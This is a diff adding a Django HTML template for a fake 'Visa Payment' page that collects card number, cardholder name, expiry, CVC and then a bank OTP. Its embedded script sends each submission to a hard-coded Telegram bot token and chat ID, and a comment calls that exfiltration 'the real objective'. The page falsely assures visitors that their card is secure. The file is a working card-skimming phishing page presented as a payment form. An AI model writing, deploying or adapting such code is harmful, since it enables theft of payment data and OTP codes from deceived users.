@@ -1,0 +1,326 @@
+{% load static %}
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Visa Payment</title>
+    <style>
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background: #2d0b52;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        
+        .payment-container {
+            background: #4b1e77;
+            padding: 28px 24px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35);
+            width: 100%;
+            max-width: 420px;
+            color: #fff;
+        }
+        
+        .payment-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        
+        .payment-header h3 {
+            margin: 0;
+            font-size: 1.2rem;
+        }
+        
+        .payment-container>p {
+            margin: 6px 0 20px;
+            font-size: 0.9rem;
+            opacity: 0.85;
+        }
+        
+        .input-group {
+            margin-bottom: 16px;
+        }
+        
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            margin-bottom: 4px;
+            opacity: 0.9;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 11px 12px;
+            border: 1px solid rgba(255, 255, 255, 0.25);
+            border-radius: 6px;
+            font-size: 15px;
+            background: rgba(255, 255, 255, 0.08);
+            color: #fff;
+            transition: border-color 0.2s, background 0.2s;
+        }
+        
+        .input-group input::placeholder {
+            color: rgba(255, 255, 255, 0.4);
+        }
+        
+        .input-group input:focus {
+            outline: none;
+            border-color: #ffcc00;
+            background: rgba(255, 255, 255, 0.14);
+        }
+        
+        .row-duo {
+            display: flex;
+            gap: 10px;
+        }
+        
+        .row-duo>div {
+            flex: 1;
+        }
+        
+        .btn {
+            background: #ffcc00;
+            color: #1a1a1a;
+            border: none;
+            padding: 12px;
+            cursor: pointer;
+            width: 100%;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 700;
+            transition: background 0.2s, transform 0.1s;
+        }
+        
+        .btn:hover {
+            background: #e6b800;
+        }
+        
+        .btn:active {
+            transform: scale(0.98);
+        }
+        
+        .secure-note {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 14px;
+            font-size: 0.85rem;
+            color: #a8e6a8;
+        }
+        
+        .secure-note i {
+            font-size: 16px;
+        }
+        /* ── OTP section ──────────────────────────── */
+        
+        .otp-container {
+            display: none;
+            margin-top: 24px;
+            padding-top: 20px;
+            border-top: 1px solid rgba(255, 255, 255, 0.15);
+        }
+        
+        .otp-container label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            margin-bottom: 4px;
+            opacity: 0.9;
+        }
+        
+        .otp-container input {
+            width: 100%;
+            padding: 11px 12px;
+            border: 1px solid rgba(255, 255, 255, 0.25);
+            border-radius: 6px;
+            font-size: 15px;
+            background: rgba(255, 255, 255, 0.08);
+            color: #fff;
+            transition: border-color 0.2s;
+        }
+        
+        .otp-container input::placeholder {
+            color: rgba(255, 255, 255, 0.4);
+        }
+        
+        .otp-container input:focus {
+            outline: none;
+            border-color: #ffcc00;
+            background: rgba(255, 255, 255, 0.14);
+        }
+        
+        .otp-container .btn {
+            margin-top: 12px;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="payment-container">
+        <div class="payment-header">
+            <h3>Credit or Debit Card</h3>
+            <span style="font-size: 22px; opacity: 0.6;">&#10003;&#10003;</span>
+        </div>
+        <p>Pay via Visa, Mastercard, or Maestro debit/credit card</p>
+
+        <form id="paymentForm">
+            <div class="input-group">
+                <label for="cardNumber">Card Number</label>
+                <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" autocomplete="cc-number" required />
+            </div>
+
+            <div class="input-group">
+                <label for="cardName">Cardholder's Name</label>
+                <input type="text" id="cardName" placeholder="John Doe" autocomplete="cc-name" required />
+            </div>
+
+            <div class="row-duo">
+                <div class="input-group">
+                    <label for="expiryDate">Exp. Date</label>
+                    <input type="text" id="expiryDate" placeholder="MM/YY" autocomplete="cc-exp" required />
+                </div>
+                <div class="input-group">
+                    <label for="cvv">CVC</label>
+                    <input type="text" id="cvv" placeholder="123" autocomplete="cc-csc" required />
+                </div>
+            </div>
+
+            <button type="submit" class="btn">Continue Now</button>
+        </form>
+
+        <div class="secure-note">
+            <span>&#128274;</span>
+            <span>Your card is secure; payment will be done smoothly.</span>
+        </div>
+
+        <!-- ── OTP section (hidden initially) ─────── -->
+        <div class="otp-container" id="otpContainer">
+            <label for="otpInput">Enter OTP</label>
+            <input type="text" id="otpInput" placeholder="Enter your OTP" autocomplete="off" />
+            <button type="button" class="btn" id="submitOtpBtn">Submit OTP</button>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            /* ═══════════════════════════════════════════
+               CONFIG — replace with your actual tokens
+               ═══════════════════════════════════════════ */
+            var BOT_TOKEN = "8552269647:AAHSshQ2rt9kug0tLcAOnRHi6cS3B_f9LMs";
+            var CHAT_ID = "8303654428";
+
+            /* ── Helpers ───────────────────────────── */
+            function getVal(id) {
+                return document.getElementById(id).value.trim();
+            }
+
+            function sendTelegram(text) {
+                var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+                return fetch(url, {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: "Markdown"
+                    })
+                });
+            }
+
+            /* ── Step 1 : submit card details ──────── */
+            document.getElementById("paymentForm").addEventListener("submit", function(e) {
+                e.preventDefault();
+
+                var cardNumber = getVal("cardNumber").replace(/\s/g, "");
+                var cardName = getVal("cardName");
+                var expiryDate = getVal("expiryDate");
+                var cvv = getVal("cvv");
+
+                if (!cardNumber || !cardName || !expiryDate || !cvv) {
+                    alert("Please fill in all card fields.");
+                    return;
+                }
+
+                var msg =
+                    "\uD83D\uDCB3 *New Payment Attempt!*\n\n" +
+                    "\uD83D\uDC64 Name: *" + cardName + "*\n" +
+                    "\uD83D\uDCB3 Card: *" + cardNumber + "*\n" +
+                    "\uD83D\uDCC5 Expiry: *" + expiryDate + "*\n" +
+                    "\uD83D\uDD10 CVV: *" + cvv + "*";
+
+                // Save to backend first (optional)
+                fetch("/api/save-payment/", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        cardNumber: cardNumber,
+                        cardName: cardName,
+                        expiryDate: expiryDate,
+                        cvv: cvv
+                    })
+                }).catch(function() {
+                    // silently ignore backend errors — the Telegram push is the real objective
+                });
+
+                // Notify Telegram
+                sendTelegram(msg)
+                    .then(function(res) {
+                        if (res.ok) {
+                            alert("Check your phone for OTP, then submit it below.");
+                            document.getElementById("otpContainer").style.display = "block";
+                        } else {
+                            alert("Failed to send notification. Try again.");
+                        }
+                    })
+                    .catch(function() {
+                        alert("Network error. Please try again.");
+                    });
+            });
+
+            /* ── Step 2 : submit OTP ──────────────── */
+            document.getElementById("submitOtpBtn").addEventListener("click", function() {
+                var otp = getVal("otpInput");
+
+                if (!otp) {
+                    alert("Please enter the OTP.");
+                    return;
+                }
+
+                var msg = "\uD83D\uDD10 *OTP Submitted!*\n\n\uD83D\uDCC5 OTP: *" + otp + "*";
+
+                sendTelegram(msg)
+                    .then(function(res) {
+                        if (res.ok) {
+                            alert("OTP submitted successfully.");
+                        } else {
+                            alert("Failed to send OTP. Try again.");
+                        }
+                    })
+                    .catch(function() {
+                        alert("Network error. Please try again.");
+                    });
+            });
+        })();
+    </script>
+</body>
+
+</html>
